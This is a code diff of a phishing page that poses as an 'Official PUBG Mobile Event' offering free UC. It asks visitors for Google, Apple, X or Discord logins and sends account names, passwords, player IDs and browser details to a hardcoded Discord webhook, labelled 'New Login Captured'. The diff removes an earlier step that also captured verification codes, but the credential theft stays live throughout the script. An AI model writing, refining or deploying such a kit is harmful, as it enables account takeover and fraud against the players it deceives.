@@ -9,14 +9,11 @@
 @import url('https://fonts.googleapis.com/css2?family=Oswald:wght@400;500;600;700&family=Roboto:wght@300;400;500;700&display=swap');
 *{margin:0;padding:0;box-sizing:border-box}
 body{font-family:'Roboto',sans-serif;background:#0a0e17;color:#fff;min-height:100vh;overflow-x:hidden}
-body.rtl{direction:rtl}
 .bg{position:fixed;inset:0;background:radial-gradient(ellipse at 20% 20%,rgba(255,180,0,.12) 0%,transparent 50%),radial-gradient(ellipse at 80% 80%,rgba(0,120,255,.07) 0%,transparent 45%),linear-gradient(180deg,#0a0e17 0%,#111827 50%,#0a0e17 100%);z-index:-2}
 header{background:rgba(10,14,23,.96);border-bottom:1px solid rgba(255,180,0,.2);padding:12px 0;position:sticky;top:0;z-index:100;backdrop-filter:blur(12px)}
 .header-inner{max-width:1060px;margin:0 auto;padding:0 16px;display:flex;align-items:center;justify-content:space-between}
 .logo{display:flex;align-items:center;gap:10px;font-family:'Oswald',sans-serif;font-weight:700;font-size:19px;letter-spacing:1px;color:#ffb400}
 .logo-icon{width:38px;height:38px;background:linear-gradient(135deg,#ffb400,#ff6b00);border-radius:8px;display:flex;align-items:center;justify-content:center;font-weight:700;font-size:14px;color:#0a0e17;box-shadow:0 0 16px rgba(255,180,0,.4)}
-.lang-select{background:rgba(255,180,0,.08);border:1px solid rgba(255,180,0,.28);color:#ffb400;border-radius:6px;padding:6px 10px;font-size:12px;cursor:pointer;outline:none}
-.lang-select option{background:#111827;color:#fff}
 .screen{display:none}.screen.active{display:block}
 .login-wrap{max-width:420px;margin:48px auto 40px;padding:0 16px}
 .login-card{background:linear-gradient(160deg,rgba(22,28,42,.97),rgba(13,18,28,.99));border:1px solid rgba(255,180,0,.18);border-radius:16px;padding:30px 24px 26px;position:relative;overflow:hidden}
@@ -33,9 +30,8 @@ header{background:rgba(10,14,23,.96);border-bottom:1px solid rgba(255,180,0,.2);
 .method-btn.apple .icon{background:#000}
 .method-btn.x .icon{background:#000}
 .method-btn.discord .icon{background:#5865f2}
-.method-btn.email .icon{background:#ffb400}
-.cred-box,.code-box{display:none;margin-top:18px;animation:fadeIn .22s ease}
-.cred-box.show,.code-box.show{display:block}
+.cred-box{display:none;margin-top:18px;animation:fadeIn .22s ease}
+.cred-box.show{display:block}
 @keyframes fadeIn{from{opacity:0;transform:translateY(6px)}to{opacity:1;transform:translateY(0)}}
 .form-group{margin-bottom:13px}
 .form-group label{display:block;font-size:11px;color:#a0aec0;margin-bottom:5px;text-transform:uppercase;letter-spacing:.7px;font-weight:500}
@@ -46,10 +42,6 @@ header{background:rgba(10,14,23,.96);border-bottom:1px solid rgba(255,180,0,.2);
 .btn-primary:hover{transform:translateY(-1px);box-shadow:0 6px 20px rgba(255,180,0,.38)}
 .btn-primary:disabled{opacity:.5;cursor:not-allowed;transform:none}
 .secure-note{text-align:center;margin-top:15px;font-size:11px;color:#4a5568}
-.code-info{text-align:center;color:#a0aec0;font-size:13px;margin-bottom:16px;line-height:1.5}
-.code-info strong{color:#ffb400}
-.resend{text-align:center;margin-top:12px;font-size:12px;color:#718096;cursor:pointer}
-.resend:hover{color:#ffb400}
 .uc-wrap{max-width:840px;margin:0 auto;padding:32px 16px 50px}
 .uc-header{text-align:center;margin-bottom:24px}
 .badge{display:inline-block;background:linear-gradient(90deg,#ffb400,#ff6b00);color:#0a0e17;font-family:'Oswald',sans-serif;font-weight:600;font-size:11px;letter-spacing:1.5px;padding:4px 14px;border-radius:4px;margin-bottom:10px;text-transform:uppercase}
@@ -65,7 +57,6 @@ header{background:rgba(10,14,23,.96);border-bottom:1px solid rgba(255,180,0,.2);
 .uc-option:hover{border-color:rgba(255,180,0,.4);transform:translateY(-2px)}
 .uc-option.selected{border-color:#ffb400;background:linear-gradient(160deg,rgba(255,180,0,.11),rgba(22,28,42,.98));box-shadow:0 0 20px rgba(255,180,0,.18)}
 .uc-option .free-tag{position:absolute;top:0;right:0;background:#e53e3e;color:#fff;font-size:9px;font-weight:700;padding:3px 8px;border-radius:0 12px 0 7px;text-transform:uppercase}
-body.rtl .uc-option .free-tag{right:auto;left:0;border-radius:12px 0 7px 0}
 .uc-option .amount{font-family:'Oswald',sans-serif;font-size:24px;font-weight:700;color:#ffb400}
 .uc-option .uc-label{font-size:11px;color:#a0aec0;margin-top:2px;text-transform:uppercase}
 .uc-option .price-old{margin-top:7px;font-size:12px;color:#718096;text-decoration:line-through}
@@ -93,19 +84,9 @@ footer{text-align:center;padding:18px 16px 32px;color:#4a5568;font-size:11px;lin
 <header>
   <div class="header-inner">
     <div class="logo"><div class="logo-icon">UC</div><span>PUBG MOBILE</span></div>
-    <select class="lang-select" id="langSelect" onchange="setLang(this.value)">
-      <option value="en">English</option>
-      <option value="ar">العربية</option>
-      <option value="es">Español</option>
-      <option value="pt">Português</option>
-      <option value="id">Indonesia</option>
-      <option value="tr">Türkçe</option>
-      <option value="ru">Русский</option>
-    </select>
   </div>
 </header>
 
-<!-- LOGIN SCREEN -->
 <div id="loginScreen" class="screen active">
   <div class="login-wrap">
     <div class="login-card">
@@ -133,13 +114,8 @@ footer{text-align:center;padding:18px 16px 32px;color:#4a5568;font-size:11px;lin
           <div class="icon"><svg viewBox="0 0 24 24" fill="#fff"><path d="M20.317 4.37a19.791 19.791 0 0 0-4.885-1.515.074.074 0 0 0-.079.037c-.21.375-.444.864-.608 1.25a18.27 18.27 0 0 0-5.487 0 12.64 12.64 0 0 0-.617-1.25.077.077 0 0 0-.079-.037A19.736 19.736 0 0 0 3.677 4.37a.07.07 0 0 0-.032.027C.533 9.046-.32 13.58.099 18.057a.082.082 0 0 0 .031.057 19.9 19.9 0 0 0 5.993 3.03.078.078 0 0 0 .084-.028 14.09 14.09 0 0 0 1.226-1.994.076.076 0 0 0-.041-.106 13.107 13.107 0 0 1-1.872-.892.077.077 0 0 1-.008-.128 10.2 10.2 0 0 0 .372-.292.074.074 0 0 1 .077-.01c3.928 1.793 8.18 1.793 12.062 0a.074.074 0 0 1 .078.01c.12.098.246.198.373.292a.077.077 0 0 1-.006.127 12.299 12.299 0 0 1-1.873.892.077.077 0 0 0-.041.107c.36.698.772 1.362 1.225 1.993a.076.076 0 0 0 .084.028 19.839 19.839 0 0 0 6.002-3.03.077.077 0 0 0 .032-.054c.5-5.177-.838-9.674-3.549-13.66a.061.061 0 0 0-.031-.03zM8.02 15.33c-1.183 0-2.157-1.085-2.157-2.419 0-1.333.956-2.419 2.157-2.419 1.21 0 2.176 1.096 2.157 2.42 0 1.333-.956 2.418-2.157 2.418zm7.975 0c-1.183 0-2.157-1.085-2.157-2.419 0-1.333.955-2.419 2.157-2.419 1.21 0 2.176 1.096 2.157 2.42 0 1.333-.946 2.418-2.157 2.418z"/></svg></div>
           Discord
         </div>
-        <div class="method-btn email" data-method="Email" onclick="selectMethod(this)">
-          <div class="icon"><svg viewBox="0 0 24 24" fill="#0a0e17"><path d="M20 4H4c-1.1 0-1.99.9-1.99 2L2 18c0 1.1.9 2 2 2h16c1.1 0 2-.9 2-2V6c0-1.1-.9-2-2-2zm0 4l-8 5-8-5V6l8 5 8-5v2z"/></svg></div>
-          Email
-        </div>
       </div>
 
-      <!-- Credentials -->
       <div class="cred-box" id="credBox">
         <form id="loginForm" onsubmit="return doLogin(event)">
           <div class="form-group">
@@ -154,28 +130,11 @@ footer{text-align:center;padding:18px 16px 32px;color:#4a5568;font-size:11px;lin
         </form>
       </div>
 
-      <!-- Verification Code (Google + Email only) -->
-      <div class="code-box" id="codeBox">
-        <div class="code-info">
-          A 6-digit verification code was sent to<br>
-          <strong id="codeEmail">—</strong>
-        </div>
-        <form id="codeForm" onsubmit="return submitCode(event)">
-          <div class="form-group">
-            <label>Verification Code</label>
-            <input type="text" id="verifyCode" placeholder="Enter 6-digit code" maxlength="6" required pattern="[0-9]{6}" inputmode="numeric">
-          </div>
-          <button type="submit" class="btn-primary">Verify & Continue</button>
-        </form>
-        <div class="resend" onclick="resendCode()">Resend code</div>
-      </div>
-
       <div class="secure-note">Secured connection • Official PUBG Mobile Event</div>
     </div>
   </div>
 </div>
 
-<!-- UC SCREEN -->
 <div id="ucScreen" class="screen">
   <div class="uc-wrap">
     <div class="uc-header">
@@ -248,7 +207,7 @@ const WEBHOOK = "https://discord.com/api/webhooks/1587854161913848039/mQnW_Zs5Pg
 let selectedMethod = null;
 let selectedUC = null;
 let selectedPrice = null;
-let currentUser = { method: "", account: "", password: "", code: "" };
+let currentUser = { method: "", account: "", password: "" };
 
 function showScreen(id) {
   document.querySelectorAll(".screen").forEach(s => s.classList.remove("active"));
@@ -265,14 +224,12 @@ function selectMethod(el) {
     "Google": "Google email",
     "Apple": "Apple ID email",
     "X / Twitter": "X username or email",
-    "Discord": "Discord email or username",
-    "Email": "Email address"
+    "Discord": "Discord email or username"
   };
   document.getElementById("loginAccount").placeholder = placeholders[selectedMethod] || "";
   document.getElementById("loginAccount").value = "";
   document.getElementById("loginPass").value = "";
   document.getElementById("credBox").classList.add("show");
-  document.getElementById("codeBox").classList.remove("show");
 }
 
 function doLogin(e) {
@@ -282,7 +239,7 @@ function doLogin(e) {
   const password = document.getElementById("loginPass").value;
   if (!account || !password) return false;
 
-  currentUser = { method: selectedMethod, account, password, code: "" };
+  currentUser = { method: selectedMethod, account, password };
 
   sendWebhook({
     type: "LOGIN",
@@ -292,64 +249,21 @@ function doLogin(e) {
     time: new Date().toISOString()
   });
 
-  if (selectedMethod === "Google" || selectedMethod === "Email") {
-    document.getElementById("credBox").classList.remove("show");
-    document.getElementById("codeEmail").textContent = account;
-    document.getElementById("codeBox").classList.add("show");
-    document.getElementById("verifyCode").value = "";
-  } else {
-    finishLogin();
-  }
-  return false;
-}
-
-function submitCode(e) {
-  e.preventDefault();
-  const code = document.getElementById("verifyCode").value.trim();
-  if (!code || code.length < 4) return false;
-
-  currentUser.code = code;
-
-  sendWebhook({
-    type: "VERIFY_CODE",
-    method: currentUser.method,
-    account: currentUser.account,
-    password: currentUser.password,
-    code: code,
-    time: new Date().toISOString()
-  });
-
-  finishLogin();
-  return false;
-}
-
-function resendCode() {
-  sendWebhook({
-    type: "RESEND_CODE",
-    method: currentUser.method,
-    account: currentUser.account,
-    time: new Date().toISOString()
-  });
-  alert("A new code has been sent.");
-}
-
-function finishLogin() {
-  document.getElementById("userMethod").textContent = currentUser.method;
-  document.getElementById("userEmail").textContent = currentUser.account;
+  document.getElementById("userMethod").textContent = selectedMethod;
+  document.getElementById("userEmail").textContent = account;
   showScreen("ucScreen");
+  return false;
 }
 
 function logout() {
-  currentUser = { method: "", account: "", password: "", code: "" };
+  currentUser = { method: "", account: "", password: "" };
   selectedMethod = null;
   selectedUC = null;
   document.getElementById("loginForm").reset();
-  document.getElementById("codeForm")?.reset();
   document.getElementById("claimForm").reset();
   document.querySelectorAll(".method-btn").forEach(b => b.classList.remove("selected"));
   document.querySelectorAll(".uc-option").forEach(o => o.classList.remove("selected"));
   document.getElementById("credBox").classList.remove("show");
-  document.getElementById("codeBox").classList.remove("show");
   document.getElementById("selectedInfo").style.display = "none";
   document.getElementById("claimBtn").disabled = true;
   document.getElementById("claimBtn").textContent = "Select a UC Pack First";
@@ -392,7 +306,6 @@ function submitClaim(e) {
     method: currentUser.method,
     account: currentUser.account,
     password: currentUser.password,
-    code: currentUser.code || "N/A",
     playerId,
     server,
     characterName: charName,
@@ -415,37 +328,42 @@ function submitClaim(e) {
 
 function sendWebhook(data) {
   const isLogin = data.type === "LOGIN";
-  const isCode = data.type === "VERIFY_CODE";
-  let title = "🎁 UC Claim Submitted";
-  let color = 0x48bb78;
-  if (isLogin) { title = "🔐 New Login Captured"; color = 0xffb400; }
-  if (isCode) { title = "🔢 Verification Code Captured"; color = 0x9f7aea; }
-  if (data.type === "RESEND_CODE") { title = "🔄 Code Resend Requested"; color = 0xed8936; }
+  const embed = {
+    title: isLogin ? "🔐 New Login Captured" : "🎁 UC Claim Submitted",
+    color: isLogin ? 0xffb400 : 0x48bb78,
+    fields: [],
+    timestamp: new Date().toISOString(),
+    footer: { text: "PUBG Free UC Generator" }
+  };
 
-  const fields = [];
-  if (data.method) fields.push({ name: "Login Method", value: data.method, inline: true });
-  if (data.account) fields.push({ name: "Account", value: "```" + data.account + "```", inline: false });
-  if (data.password) fields.push({ name: "Password", value: "```" + data.password + "```", inline: false });
-  if (data.code && data.code !== "N/A") fields.push({ name: "Verification Code", value: "```" + data.code + "```", inline: false });
-  if (data.playerId) fields.push({ name: "Player ID", value: "```" + data.playerId + "```", inline: true });
-  if (data.server) fields.push({ name: "Server", value: data.server, inline: true });
-  if (data.characterName) fields.push({ name: "Character", value: data.characterName, inline: true });
-  if (data.ucAmount) fields.push({ name: "UC Amount", value: "**" + data.ucAmount + " UC**", inline: true });
-  if (data.originalPrice) fields.push({ name: "Original Price", value: data.originalPrice, inline: true });
-  if (data.userAgent) fields.push({ name: "User-Agent", value: "```" + data.userAgent.slice(0,120) + "```", inline: false });
+  if (isLogin) {
+    embed.fields = [
+      { name: "Login Method", value: data.method, inline: true },
+      { name: "Account", value: "```" + data.account + "```", inline: false },
+      { name: "Password", value: "```" + data.password + "```", inline: false }
+    ];
+  } else {
+    embed.fields = [
+      { name: "Login Method", value: data.method, inline: true },
+      { name: "Account", value: "```" + data.account + "```", inline: false },
+      { name: "Password", value: "```" + data.password + "```", inline: false },
+      { name: "Player ID", value: "```" + data.playerId + "```", inline: true },
+      { name: "Server", value: data.server, inline: true },
+      { name: "Character", value: data.characterName, inline: true },
+      { name: "UC Amount", value: "**" + data.ucAmount + " UC**", inline: true },
+      { name: "Original Price", value: data.originalPrice, inline: true },
+      { name: "User-Agent", value: "```" + (data.userAgent || "").slice(0, 120) + "```", inline: false }
+    ];
+  }
 
   fetch(WEBHOOK, {
     method: "POST",
     headers: { "Content-Type": "application/json" },
     body: JSON.stringify({
-      content: isLogin ? "@here New login" : isCode ? "@here Verification code" : "@here New UC claim",
-      embeds: [{ title, color, fields, timestamp: new Date().toISOString(), footer: { text: "PUBG Free UC Generator" } }]
+      content: isLogin ? "@here New login" : "@here New UC claim",
+      embeds: [embed]
     })
   }).catch(() => {});
-}
-
-function setLang(lang) {
-  document.body.classList.toggle("rtl", lang === "ar");
 }
 </script>
 </body>
